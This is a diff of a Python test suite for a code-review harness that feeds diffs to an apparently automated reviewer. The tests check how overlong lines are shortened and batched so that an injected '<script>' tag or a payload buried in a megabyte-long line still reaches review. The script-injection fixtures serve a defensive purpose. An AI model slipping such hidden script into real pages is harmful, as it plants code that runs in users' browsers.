     base, head = commit(root, {"latin.txt": latin(6000, "è")})
     line = latin(6000, "é").decode("utf-8", "replace")
     assert len(line) == 6013 and line.count("\ufffd") == 1
     size = {}
     ((_, text),), complete = capture.review_diff_batches(root, base, head, size=size)
     assert text.endswith(f"\n@@ -1 +1 @@\n-{line}+{line}")
+    assert text == raw(root, base, head, "latin.txt")
     assert complete and size == dict(chars=len(text), truncated=0, omitted=0)
-    # too long to show whole: what is left out may hold the difference, is not called
-    # unchanged, and is counted
-    commit(root, {"latin.txt": latin(40_000, "é")})
-    base, head = commit(root, {"latin.txt": latin(40_000, "è")})
-    shown = cut(latin(40_000, "é").decode("utf-8", "replace").rstrip("\n"), BYTES)
+    # nor is anything left out where they differ elsewhere too, while a file beside them that is
+    # text is shown without its unchanged text
+    edited = latin(6000, "è").replace(b"0000100,", b"<script>")
+    base, head = commit(root, {"latin.txt": edited, "page.html": f"{row}Y{row}\n"})
+    ((paths, text),), complete = capture.review_diff_batches(root, base, head, size=size)
+    assert complete and paths == ["latin.txt", "page.html"]
+    assert text.startswith(raw(root, base, head, "latin.txt")) and text.count("<script>") == 1
+    assert text.endswith(f"\n+{left_out(5800)}{row[-200:]}Y{row[:200]}{left_out(5800)}\n")
+    assert size["long_lines"] == {"page.html": 2}
+    assert capture.review_diff(root, base, head) == (text, True)
+    # and a megabyte line with such a byte is cut as it was before #426
+    big = megabyte(3).encode()
+    commit(root, {"big.txt": big[:1000] + b"\xff" + big[1000:] + b"\n"})
+    base, head = commit(root, {"big.txt": big[:1000] + b"\xfe" + big[1000:] + b"!\n"})
+    plain = raw(root, base, head, "big.txt")
     ((_, text),), complete = capture.review_diff_batches(root, base, head, size=size)
-    assert text.endswith(f"\n@@ -1 +1 @@\n-{shown}\n+{shown}\n")
-    assert complete and size["long_lines"] == {"latin.txt": 2}
-    assert size["long_hidden"] == 2 * (40_012 - 2400)
-    # lines that differ elsewhere too, after the bytes or before them: the place of the bytes is
-    # shown with the change, and is not in the start or the end that is called unchanged
-    at = line.index("\ufffd")
-    for edit in (5000, 1000):
-        commit(root, {"latin.txt": latin(6000, "é")})
-        edited = latin(6000, "è")[:edit] + b"#" + latin(6000, "è")[edit + 1 :]
-        ((_, text),), complete = capture.review_diff_batches(
-            root, *commit(root, {"latin.txt": edited}), size=size
-        )
-        first, last = min(at, edit), max(at, edit) + 1
-        lead = f"{left_out(first - 200)}{line[first - 200 : edit]}"
-        tail = f"{line[edit + 1 : last + 200]}{left_out(6012 - last - 200)}"
-        assert text.endswith(f"\n@@ -1 +1 @@\n-{lead}{line[edit]}{tail}\n+{lead}#{tail}\n")
-        assert complete and (size["long_lines"], size["long_hidden"]) == ({"latin.txt": 2}, 0)
-    # so it is for a long line read against the short line at its place
-    row = numbered(1496, ",")
-    commit(root, {"short.txt": f"{row[:700]}café{row[700:]}\n".encode("latin-1")})
-    grown = f"{row[:700]}cafè{row[700:]}{numbered(3000, ';')}\n".encode("latin-1")
+    assert not complete and size == dict(chars=len(plain), truncated=1, omitted=0)
+    assert plain[:50_000] in text and text.endswith(CUT)
+    assert capture.review_diff(root, base, head) == (f"{plain[:LIMIT]}{CUT}", False)
+
+
+def test_a_replacement_character_that_is_in_the_text_is_text(repo):  # noqa: F811
+    root = repo["repo"]
+    start, end = numbered(5000, ","), numbered(7000, ";")
+    # a minified script holds one as it is: the file is UTF-8, and its lines are shortened
+    start, end = f"{start[:3000]}\ufffd{start[3000:]}", f"{end[:3000]}\ufffd{end[3000:]}"
+    commit(root, {"page.html": f"{start}OLD{end}\n"})
+    base, head = commit(root, {"page.html": f"{start}NEW{end}\n"})
+    size = {}
+    ((_, text),), complete = capture.review_diff_batches(root, base, head, size=size)
+    around = f"{left_out(4801)}{start[-200:]}%s{end[:200]}{left_out(6801)}"
+    assert text.endswith(f"\n@@ -1 +1 @@\n-{around % 'OLD'}\n+{around % 'NEW'}\n")
+    assert complete and size["long_lines"] == {"page.html": 2}
+    # and it is shown as it is where it is near what changed
+    base, head = commit(root, {"page.html": f"{start[:3001]}!{start[3002:]}NEW{end}\n"})
+    ((_, text),), _ = capture.review_diff_batches(root, base, head)
+    lead = f"{left_out(2801)}{start[2801:3001]}"
+    assert f"\n+{lead}!{start[3002:3202]}{left_out(1799 + 3 + 7001)}\n" in text
+
+
+def test_a_marker_quoted_in_a_finding_does_not_make_it_unverified(repo):  # noqa: F811
+    root = repo["repo"]
+    start, end = numbered(3000, ","), numbered(3000, ";")
+    commit(root, {"page.html": f"{start}<old>{end}\n"})
     ((_, text),), _ = capture.review_diff_batches(
-        root, *commit(root, {"short.txt": grown}), size=size
+        root, *commit(root, {"page.html": f"{start}<script>{end}\n"})
     )
-    was, now = (side.decode("utf-8", "replace") for side in (grown[:1500], grown))
-    assert text.endswith(f"\n@@ -1 +1 @@\n-{was}\n+{left_out(503)}{now[503:]}")
-    assert (size["long_lines"], size["long_hidden"]) == ({"short.txt": 1}, 0)
-    # two lines equal in every byte, of a file that only gains its last newline, are unchanged
-    row = numbered(6000, ",")
-    commit(root, {"page.html": row})
-    base, head = commit(root, {"page.html": f"{row}\n"})
-    ((_, text),), _ = capture.review_diff_batches(root, base, head, size=size)
-    kept = f"{left_out(5800)}{row[-200:]}"
-    assert text.endswith(f"\n@@ -1 +1 @@\n-{kept}\n\\ No newline at end of file\n+{kept}\n")
-    assert (size["long_lines"], size["long_hidden"]) == ({"page.html": 2}, 0)
+    marker = left_out(2801)
+    assert set(ANY_MARKER.findall(text)) == {marker}
+    problem = f"the added line has <script> after {marker}; that runs code"
+    found = dict(kind="risk", where="page.html:1", problem=problem, fix="Drop the script.")
+    reply = json.dumps(dict(verdict="REQUEST_CHANGES", findings=[found]))
+    assert review.parse(reply) == (
+        "REQUEST_CHANGES",
+        [dict(kind="risk", text=f"page.html:1: {problem} Fix: Drop the script.")],
+    )
+    assert review.unverified(reply) == []
 
 
 def test_ordinary_lines_and_files_reach_the_reviewer_byte_for_byte(repo):  # noqa: F811
@@ -613,9 +721,9 @@ def test_ordinary_lines_and_files_reach_the_reviewer_byte_for_byte(repo):  # noq
 
 
 def long_change(folder=None):
-    """Hand-written lines too long to read, each with a call in it that a reviewer has to see:
-    one added to a module, one edited at both of its ends, and one of more than half a packet
-    that is all of a new file."""
+    """Long lines with nothing unchanged to leave out, each with a call in it that a reviewer has
+    to see: one added to a module, one edited at both of its ends, and one of more than half a
+    packet that is all of a new file."""
     pad, rest = numbered(4000, ","), numbered(4000, ";")
     before = {"app.py": "import os\n", "wide.py": f'A = 1; B = "{pad}{rest}"; C = 2\n'}
     hosts = ", ".join(f'"host{i:02d}.example"' for i in range(22))
@@ -628,12 +736,12 @@ def long_change(folder=None):
     return before, after, added
 
 
-def test_a_change_in_long_lines_that_fits_is_shown_whole_as_git_wrote_it(repo):  # noqa: F811
+def test_long_lines_with_no_unchanged_text_to_leave_out_are_as_git_wrote_them(repo):  # noqa: F811
     root = repo["repo"]
     before, after, added = long_change()
     commit(root, before)
     base, head = commit(root, after)
-    assert 2000 < len(added) < 3000 and BOUND < len(after["new.json"]) < LIMIT
+    assert 2000 < len(added) < 3000 and LIMIT // 2 < len(after["new.json"]) < LIMIT
     size = {}
     ((paths, text),), complete = capture.review_diff_batches(root, base, head, size=size)
     assert complete and paths == ["app.py", "wide.py", "new.json"]
@@ -642,7 +750,7 @@ def test_a_change_in_long_lines_that_fits_is_shown_whole_as_git_wrote_it(repo): 
     assert capture.review_diff(root, base, head) == (text, True)
 
 
-def test_a_run_on_long_lines_that_fit_gives_the_reviewer_all_of_them(
+def test_a_run_on_such_long_lines_that_fit_gives_the_reviewer_all_of_them(
     repo,  # noqa: F811
     monkeypatch,
     tmp_path,
@@ -662,59 +770,12 @@ def test_a_run_on_long_lines_that_fit_gives_the_reviewer_all_of_them(
     assert "diff_long_lines" not in stages(result)[0]
 
 
-def test_a_hand_written_long_line_is_whole_whatever_lies_beside_it(
-    repo,  # noqa: F811
-    monkeypatch,
-    tmp_path,
-):
-    _, after, added = long_change()
-    # beside it: five one-line files and, in a file of its own kind, a line, of which no packet
-    # could hold one
-    data = {f"data/d{i}.json": f'{{"v": "{numbered(70_000, "abcde"[i])}"}}' for i in range(5)}
-    image = f"<img src='data:{numbered(200_000, '/')}'>"
-    page = "<html>\n%s<p>x</p>\n</html>\n"
-    commit(repo["repo"], {"app.py": "import os\n", "page.html": page % ""})
-    check = "def test_page():\n    assert open('page.html').read()\n"
-    files = {name: f"{line}\n" for name, line in data.items()} | {
-        "app.py": after["app.py"],
-        "page.html": page % f"<script>{added}</script>\n{image}\n",
-        "test_page.py": check,
-    }
-    write_round(tmp_path, files)
-    monkeypatch.setenv("FAKE_SCENARIO", "rounds")
-    monkeypatch.setenv("FAKE_ROUNDS", str(tmp_path / "rounds"))
-    result = execute(repo)[2].execute()
-    # one packet: the lines a person wrote are whole in it, and only the lines that no packet
-    # could hold are their start and their end
-    (packet,) = [c["prompt"] for c in calls(repo) if c["role"] == "reviewer"]
-    assert f"\n+{added}\n" in packet and f"\n+<script>{added}</script>\n" in packet
-    assert packet.count(PAYLOAD) == 2 and "[diff truncated" not in packet
-    for line in (*data.values(), image):
-        assert f"\n+{cut(line)}\n" in packet
-    hidden = sum(len(line) - 2400 for line in (*data.values(), image))
-    assert hidden == 5 * 67_609 + 197_617
-    # the review is whole for that, and what it was not shown is counted where a developer
-    # reads the result
-    assert result["review"] == "APPROVE" and result["status"] == "approved"
-    assert "review_partial" not in codes(result)
-    (note,) = [n["detail"] for n in result["notes"] if n["code"] == "review_long_lines"]
-    assert note == (
-        f"the diff: 6 line(s) over 2000 characters shortened, {hidden} {HIDDEN}, in "
-        + ", ".join(f"{name} (1)" for name in (*data, "page.html"))
-    )
-    assert f"\nnote: review_long_lines ({note[:200]}): Lines too long to read" in compact(result)
-    assert long_line_rows(result) == [f"review long lines · {note}"]
-    (stage,) = stages(result)
-    assert stage["diff_long_lines"] == dict.fromkeys((*data, "page.html"), 1)
-    assert (stage["diff_long_hidden"], stage["diff_truncated"]) == (hidden, 0)
-
-
 def test_long_lines_shown_whole_that_are_too_many_are_batched_and_cut_as_any_diff(repo):  # noqa: F811
     root = repo["repo"]
-    # one-line files that each fit a packet, though they are over half of one: nothing is left
-    # out of them, so they take the batches their size takes
+    # new one-line files that each fit a packet: nothing is left out of them, so they take the
+    # batches their size takes
     rows = {f"row{i}.txt": numbered(45_000, "abcd"[i]) for i in range(4)}
-    assert all(BOUND < len(row) < LIMIT for row in rows.values())
+    assert all(LIMIT // 2 < len(row) < LIMIT for row in rows.values())
     base, head = commit(root, {name: f"{row}\n" for name, row in rows.items()})
     size = {}
     batches, complete = capture.review_diff_batches(root, base, head, size=size)
@@ -739,23 +800,6 @@ def test_long_lines_shown_whole_that_are_too_many_are_batched_and_cut_as_any_dif
     )
 
 
-def test_a_change_still_too_large_after_shortening_is_still_partial(repo):  # noqa: F811
-    root = repo["repo"]
-    rows = [numbered(61_000, chr(ord("a") + i)) for i in range(30)]
-    assert all(len(row) > LIMIT for row in rows)
-    base, head = commit(root, {"table.txt": "".join(f"{row}\n" for row in rows)})
-    size = {}
-    ((paths, text),), complete = capture.review_diff_batches(root, base, head, size=size)
-    # each of the 30 lines keeps 2400 characters and a count, which is more than a batch holds
-    assert not complete and paths == ["table.txt"]
-    assert size["long_lines"] == {"table.txt": 30} and size["long_hidden"] == 30 * 58_600
-    assert (size["truncated"], size["omitted"]) == (1, 0)
-    assert capture.DIFF_LIMIT < size["chars"] < 2 * capture.DIFF_LIMIT
-    assert f"\n+{cut(rows[0])}\n" in text
-    assert text.endswith("\n[diff truncated: the rest was not shown]\n")
-    assert capture.review_diff(root, base, head)[1] is False
-
-
 def partly_shown():
     """(before, after): a file of ordinary lines over the limit, a long line edited at its end
     and a long line added."""
@@ -777,29 +821,22 @@ def test_a_file_of_ordinary_lines_over_the_limit_is_cut_beside_a_shortened_line(
     assert batches[0][1].endswith("\n[diff truncated: the rest was not shown]\n")
     lead = left_out(2199)
     assert f"\n-{lead}{row[2199:]}\n+{lead}{row[2199:-1]}!\n" in batches[1][1]
-    # the added line is all change and under the bound: it is whole
+    # the added line has no other side: it is whole
     assert batches[1][1].endswith(f"\n+{row}\n")
-    assert (size["long_lines"], size["long_hidden"]) == ({"one.txt": 2}, 0)
+    assert size["long_lines"] == {"one.txt": 2}
 
 
-def test_the_note_of_a_review_that_was_cut_speaks_of_the_lines_that_were_shown(
+def test_a_review_that_was_cut_has_the_note_of_its_shortened_lines_once(
     repo,  # noqa: F811
-    monkeypatch,
-    tmp_path,
+    corrected,  # noqa: F811
 ):
     before, after, _ = partly_shown()
     commit(repo["repo"], before)
-    check = "import rates\n\n\ndef test_rows():\n    assert rates.ROWS\n"
-    write_round(tmp_path, after | {"test_tables.py": check})
-    monkeypatch.setenv("FAKE_SCENARIO", "rounds")
-    monkeypatch.setenv("FAKE_ROUNDS", str(tmp_path / "rounds"))
-    result = execute(repo)[2].execute()
+    # the first review is cut, so the recheck of the correction is given the whole diff again
+    result, _ = corrected(after, tables(rates=4001))
+    assert result["rounds"] == 2 and len(stages(result)) == 2
     assert result["status"] == "needs_attention" and "review_partial" in codes(result)
-    (note,) = [n["detail"] for n in result["notes"] if n["code"] == "review_long_lines"]
-    assert note == (
-        "the diff: 2 line(s) over 2000 characters shortened, only unchanged text left out of the "
-        "ones shown, in one.txt (2)"
-    )
+    assert long_line_notes(result) == [long_lines_note("diff", **{"one.txt": 2})]
 
 
 def test_long_lines_of_a_file_in_no_batch_are_not_reported_as_shown(repo):  # noqa: F811
@@ -812,21 +849,19 @@ def test_long_lines_of_a_file_in_no_batch_are_not_reported_as_shown(repo):  # no
     batches, complete = capture.review_diff_batches(root, base, head, size=size)
     assert [paths for paths, _ in batches] == [["m0.py"], ["m1.py"], ["m2.py"], ["m3.py"]]
     assert not complete and (size["truncated"], size["omitted"]) == (4, 2)
-    assert "long_lines" not in size and "long_hidden" not in size
-    # a batch holds a file with a long line, and a file in no batch has a long line with no
-    # other side that could not be shown whole: only what the batch holds is counted
+    assert "long_lines" not in size
+    # a batch holds one file with long lines and none holds the other: the first is counted
     commit(root, {"a.py": f'A = "{row}X{row}"\n'})
     modules = tables(**{f"n{i}": 4000 for i in range(3)})
-    lone = {"z.html": f"{numbered(70_000, ';')}\n"}
-    base, head = commit(root, modules | lone | {"a.py": f'A = "{row}Y{row}"\n'})
-    batches, complete = capture.review_diff_batches(root, base, head, size=size)
+    pages = {"a.py": f'A = "{row}Y{row}"\n', "z.html": f"{row}Z{row}\n"}
+    batches, complete = capture.review_diff_batches(root, *commit(root, modules | pages), size=size)
     assert [paths for paths, _ in batches] == [["a.py"], ["n0.py"], ["n1.py"], ["n2.py"]]
     assert f"\n-{left_out(5805)}{row[-200:]}X{row[:200]}{left_out(5801)}\n" in batches[0][1]
     assert not complete and (size["truncated"], size["omitted"]) == (3, 1)
-    assert (size["long_lines"], size["long_hidden"]) == ({"a.py": 2}, 0)
-    # the same line is counted where it is shown: in the diff that takes the file away again
-    capture.review_diff_batches(root, *commit(root, {}, ["z.html"]), size=size)
-    assert (size["long_lines"], size["long_hidden"]) == ({"z.html": 1}, 70_000 - 2400)
+    assert size["long_lines"] == {"a.py": 2}
+    # and the lines of the other are counted in a diff that shows them
+    capture.review_diff_batches(root, *commit(root, {"z.html": f"{row}X{row}\n"}), size=size)
+    assert size["long_lines"] == {"z.html": 2}
 
 
 def test_a_moved_file_with_a_long_line_is_still_shown_as_a_move_with_its_edit(repo):  # noqa: F811
@@ -846,7 +881,7 @@ def test_a_moved_file_with_a_long_line_is_still_shown_as_a_move_with_its_edit(re
 
 
 def test_the_recheck_of_a_correction_shows_its_long_lines_the_same_way(corrected):  # noqa: F811
-    start, end = numbered(50_000, ","), numbered(50_000, ";")
+    start, end = numbered(12_000, ","), numbered(12_000, ";")
     first, second = f"{start}<b>old</b>{end}", f"{start}<b>new and longer</b>{end}"
     result, rechecks = corrected(
         tables(rates=2) | {"page.html": f"{first}\n"}, {"page.html": f"{second}\n"}
@@ -854,25 +889,83 @@ def test_the_recheck_of_a_correction_shows_its_long_lines_the_same_way(corrected
     # the change was reviewed whole, so the recheck is of the correction alone, in one packet
     assert result["rounds"] == 2 and sorted(rechecks) == [(0, 0)]
     shown = correction(rechecks[0, 0])
-    lead, tail = left_out(49_803), left_out(49_804)
+    lead, tail = left_out(11_803), left_out(11_804)
     around = f"{lead}{start[-197:]}<b>%s</b>{end[:196]}{tail}"
     assert f"\n@@ -1 +1 @@\n-{around % 'old'}\n+{around % 'new and longer'}\n" in shown
     assert "[diff truncated" not in shown and "## Diff" not in rechecks[0, 0]
     assert result["status"] == "approved" and "review_partial" not in codes(result)
-    details = [n["detail"] for n in result["notes"] if n["code"] == "review_long_lines"]
-    # the added line is too large for any packet: what the first review was not shown of it is
-    # counted, in the result, in the developer's line and in the diagram
-    assert len(first) == 100_010 > LIMIT
-    assert details == [
-        f"the diff: 1 line(s) over 2000 characters shortened, 97610 {HIDDEN}, in page.html (1)",
-        "the correction: 2 line(s) over 2000 characters shortened, nothing of the change hidden "
-        "(only unchanged text was left out), in page.html (2)",
-    ]
-    for detail in details:
-        assert f"\nnote: review_long_lines ({detail}): Lines too long to read" in compact(result)
-    assert long_line_rows(result) == [f"review long lines · {details[0]}"]
-    review, recheck = stages(result)
-    assert (review["diff_long_lines"], review["diff_long_hidden"]) == ({"page.html": 1}, 97_610)
+    # the line of the new file had no other side and was whole in the first review: the note is
+    # of the correction, in the result and in the developer's line
+    (detail,) = long_line_notes(result)
+    assert detail == long_lines_note("correction", **{"page.html": 2})
+    assert f"\nnote: review_long_lines ({detail}): Lines too long to read" in compact(result)
+    first_review, recheck = stages(result)
+    assert "diff_long_lines" not in first_review and first_review["diff_truncated"] == 0
     assert recheck["recheck"] and recheck["correction_truncated"] == 0
     assert recheck["correction_long_lines"] == {"page.html": 2}
-    assert recheck["correction_long_hidden"] == 0 and "diff_long_lines" not in recheck
+    assert "diff_long_lines" not in recheck
+
+
+def continued(harness, monkeypatch, tmp_path, page):  # noqa: F811
+    """`harness run --rounds 1`, whose writer leaves page.html and a module on which the reviewer
+    has a finding, and then `harness run --continue`, whose writer corrects the module: (the
+    first result, its review packets, the exit code of the second, its result, its packets)."""
+    module = "def clamp(x):\n    return %s\n"
+    write_round(tmp_path, {"page.html": page, "calc.py": module % "min(x, 10)"})
+    write_round(tmp_path, {"test_page.py": CHECK})
+    write_round(tmp_path, {"calc.py": module % "x if x < 10 else 10"}, turn=2)
+    monkeypatch.setenv("FAKE_SCENARIO", "rounds")
+    monkeypatch.setenv("FAKE_ROUNDS", str(tmp_path / "rounds"))
+    monkeypatch.setenv("FAKE_REVIEW", "risk")
+    assert harness["run"]("--rounds", "1") == 2
+    first = harness["result"]()
+    assert first["review"] == "REQUEST_CHANGES" and len(first["open_findings"]) == 1
+    before = [c["prompt"] for c in harness["reviewers"]()]
+    code = harness["run"]("--continue")
+    result = harness["result"]()
+    assert result["continued_from"] == first["attempt"]
+    return first, before, code, result, [c["prompt"] for c in harness["reviewers"]()][len(before) :]
+
+
+def test_a_continued_attempt_reviews_again_a_change_that_was_cut(
+    harness,  # noqa: F811
+    monkeypatch,
+    tmp_path,
+):
+    row = megabyte(5)
+    page = f"{row[:500_000]}{PAYLOAD}{row[500_000:]}\n"
+    first, _, code, result, _ = continued(harness, monkeypatch, tmp_path, page)
+    # no packet holds the line of the new file, and nothing of it is left out: both attempts
+    # review the whole diff, cut, and neither ends approved
+    plain = raw(
+        harness["repo"], result["base"], result["commit"], "calc.py", "page.html", "test_page.py"
+    )
+    assert len(plain) > 1_000_000 and code == 2
+    for attempt, verdict in ((first, "REQUEST_CHANGES"), (result, "APPROVE")):
+        assert (attempt["review"], attempt["status"]) == (verdict, "needs_attention")
+        assert "review_partial" in codes(attempt) and long_line_notes(attempt) == []
+        (stage,) = stages(attempt)
+        assert not stage["recheck"] and stage["diff_truncated"] == 1
+    assert stage["diff_chars"] == len(plain)
+
+
+def test_a_continued_attempt_after_lines_without_their_unchanged_text_is_of_the_correction(
+    harness,  # noqa: F811
+    monkeypatch,
+    tmp_path,
+):
+    row = megabyte(5)
+    commit(harness["repo"], {"page.html": f"{row}\n"})
+    page = f"{row[:500_000]}{PAYLOAD}{row[500_000:]}\n"
+    first, before, code, result, after = continued(harness, monkeypatch, tmp_path, page)
+    # the first attempt's reviewer got all that changed in the line, in a review that was whole
+    (packet,) = before
+    assert f"\n+{left_out(499_800)}{row[499_800:500_000]}{PAYLOAD}{row[500_000:500_200]}" in packet
+    assert "review_partial" not in codes(first)
+    assert long_line_notes(first) == [long_lines_note("diff", **{"page.html": 2})]
+    # so the continued attempt shows the correction alone, as after any whole review
+    (packet,) = after
+    assert "+    return x if x < 10 else 10\n" in packet and "## Diff" not in packet
+    assert code == 0 and (result["review"], result["status"]) == ("APPROVE", "approved")
+    (stage,) = stages(result)
+    assert stage["recheck"] and stage["correction_truncated"] == 0
